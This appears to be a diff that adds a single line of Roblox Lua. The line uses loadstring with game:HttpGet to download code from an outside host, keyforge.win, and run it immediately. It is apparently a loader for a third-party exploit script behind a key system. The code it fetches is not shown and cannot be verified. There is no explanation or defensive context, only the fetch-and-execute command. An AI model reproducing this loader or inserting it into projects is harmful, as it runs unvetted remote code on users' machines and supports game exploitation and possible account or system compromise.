@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://www.keyforge.win/v1/load/cmrw2c1ra0wjbztkvdpknpn0k?e=1&script=cmt1s1ih706nf48p4ozutdczc&lsig=OQMDOO6TNMln8jGE0uyqfU7vO7RRG9fKa7vNoC8ryTo".."&_cb="..tostring(os.clock()).."-"..tostring(math.random(1,1e9)),true))()
